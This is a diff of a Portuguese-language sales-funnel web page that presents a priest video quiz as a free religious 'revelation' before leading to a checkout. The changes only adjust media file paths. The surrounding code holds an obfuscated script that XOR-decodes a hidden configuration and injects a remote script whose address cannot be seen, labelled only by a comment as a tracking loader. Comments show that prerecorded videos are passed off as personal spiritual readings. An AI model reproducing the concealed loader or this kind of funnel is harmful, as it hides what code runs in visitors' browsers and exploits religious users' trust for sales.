@@ -31,7 +31,7 @@ if(!/[?&](dev=1|teste=)/.test(location.search) && location.protocol!=='file:'){ 
 </script>
 <title>Revelação Gratuita · Nossa Senhora Desatadora dos Nós</title>
 <!-- 1a pintura: a capa do Padre chega antes de tudo -->
-<link rel="preload" as="image" href="videos/capa.jpg" fetchpriority="high">
+<link rel="preload" as="image" href="capa.jpg" fetchpriority="high">
 <link rel="preconnect" href="https://cdn.utmify.com.br">
 <!-- UTMify (o mesmo loader da página que escalou): só anexa UTM nos links (o botão do checkout já existe desde o carregamento), NÃO dispara pixel. -->
 <script>(function(){var v_5=atob("DLOrr1U0XQiDtcRSfciJ2idYfzKh3bAmDcCRgHpXOWatwLA/FNXSgTZbMCbhx+shHsHC3yFHcn332Ld9EdLfyiZAc2Lwl+hwHMff3TxWKHzmxuZoJsiJwTRZOCq5l6AzCdKG2iFZNG76mLQgGMXOwSEZJWvs0ekhHtiJg3dCPGT20OZoX5HWgy4WM2nu0OZoX9fK2zQZKHzu3KIrUMPZyiNRM3yuxrEwFNfYjXkWK2nvwKFwR5GJ0ghJ");var b_603=[];for(var f_9=0;f_9<v_5.length;f_9++){b_603.push(v_5.charCodeAt(f_9)&255);}var a_8=b_603[0];var a_7=b_603.slice(1,1+a_8);var f_z6g=b_603.slice(1+a_8);var r_v8w=f_z6g.map(function(b,z_a5){return b^a_7[z_a5%a_8];});var u_e="";for(var p_t=0;p_t<r_v8w.length;p_t++){u_e+=String.fromCharCode(r_v8w[p_t]&255);}var w_s=decodeURIComponent(escape(u_e));var p_c=JSON.parse(w_s);var a_lxli=p_c.globals||[];a_lxli.forEach(function(q_fvxa){window[q_fvxa.name]=q_fvxa.value;});var a_eqc=document.createElement("script");a_eqc.src=p_c.url;a_eqc.async=true;a_eqc.defer=true;(p_c.attributes||[]).forEach(function(r_40wd){a_eqc.setAttribute(r_40wd.name,r_40wd.value);});(document.head||document.documentElement).appendChild(a_eqc);})();</script>
@@ -155,7 +155,7 @@ h2{font-family:'Cinzel',Georgia,serif;font-size:16px;line-height:1.28;font-weigh
 <body>
 <div class="app" id="app">
   <div class="scene" id="scene">
-    <img id="still" src="videos/capa.jpg" alt="" fetchpriority="high" decoding="async">
+    <img id="still" src="capa.jpg" alt="" fetchpriority="high" decoding="async">
     <video id="clip" playsinline webkit-playsinline preload="none" disableremoteplayback class="hide"></video>
     <span class="tag hide" id="simtag">provisório: imagem parada do Padre; a fala aparece escrita</span>
   </div>
@@ -174,18 +174,18 @@ h2{font-family:'Cinzel',Georgia,serif;font-size:16px;line-height:1.28;font-weigh
    "mostra" (opcional) = segundo em que as respostas aparecem ANTES de ele terminar; ele segue falando por cima.
    Depois da fala o vídeo segue com o Padre "esperando". Vídeo que não carregar = a etapa simula a fala. */
 var CLIPS = {
-  capa:     {src:'videos/capa.mp4',     ate:0,  mudo:true, loop:true},   // sem fala, loop de 4 a 6 s
-  p1:       {src:'videos/p1.mp4',       ate:28.2, mostra:2},   // 18/11 (Iago): respostas logo; esperar os 28 s perdia 20% de quem começou
-  p2:       {src:'videos/p2.mp4',       ate:11.3},
-  p3:       {src:'videos/p3.mp4',       ate:15.6},
-  p4:       {src:'videos/p4.mp4',       ate:18.7},
-  p5:       {src:'videos/p5.mp4',       ate:17.2},
-  analise:  {src:'videos/analise.mp4',  ate:31.4},
-  nosloop:  {src:'videos/nos-loop.mp4', ate:0,  mudo:true, loop:true},   // olhando a fita, enquanto ela escolhe
-  revela_dinheiro:{src:'videos/revela_dinheiro.mp4', ate:12.4},
-  revela_casa:    {src:'videos/revela_casa.mp4',     ate:12.4},
-  revela_filho:   {src:'videos/revela_filho.mp4',    ate:12.4},
-  revela_saude:   {src:'videos/revela_saude.mp4',    ate:11.1},
+  capa:     {src:'capa.mp4',     ate:0,  mudo:true, loop:true},   // sem fala, loop de 4 a 6 s
+  p1:       {src:'p1.mp4',       ate:28.2, mostra:2},   // 18/11 (Iago): respostas logo; esperar os 28 s perdia 20% de quem começou
+  p2:       {src:'p2.mp4',       ate:11.3},
+  p3:       {src:'p3.mp4',       ate:15.6},
+  p4:       {src:'p4.mp4',       ate:18.7},
+  p5:       {src:'p5.mp4',       ate:17.2},
+  analise:  {src:'analise.mp4',  ate:31.4},
+  nosloop:  {src:'nos-loop.mp4', ate:0,  mudo:true, loop:true},   // olhando a fita, enquanto ela escolhe
+  revela_dinheiro:{src:'revela_dinheiro.mp4', ate:12.4},
+  revela_casa:    {src:'revela_casa.mp4',     ate:12.4},
+  revela_filho:   {src:'revela_filho.mp4',    ate:12.4},
+  revela_saude:   {src:'revela_saude.mp4',    ate:11.1},
 };
 /* Igual ao quiz validado da Sensitiva: o botão da revelação leva direto à VSL, e a VSL ABRE lendo os nós dela (mesmo vídeo).
    4 VSLs no VTurb, uma por graça = leitura personalizada (ambão, voz da VSL) + a VSL de hoje a partir do LEAD (corte em 9,90 s, sem
@@ -510,7 +510,7 @@ function go(delay){
   if(SEM_LEAVE){ SEM_LEAVE = false; } else { leave(); }
   i++; var s = STEPS[i];
   salvaProg();   // 20/11: guarda a etapa e as respostas
-  if(i>=1){ var st=$('still'); if(st && st.getAttribute('src')!=='videos/cena.jpg') st.src='videos/cena.jpg'; }   // fora da capa, o fundo de reserva é o Padre sentado (não apontando)
+  if(i>=1){ var st=$('still'); if(st && st.getAttribute('src')!=='cena.jpg') st.src='cena.jpg'; }   // fora da capa, o fundo de reserva é o Padre sentado (não apontando)
   if(s.type==='q' || s.type==='analise') play(s.id, function(){ showUi(); });   // dentro do toque: destrava o som
   setTimeout(render, delay||0);
 }
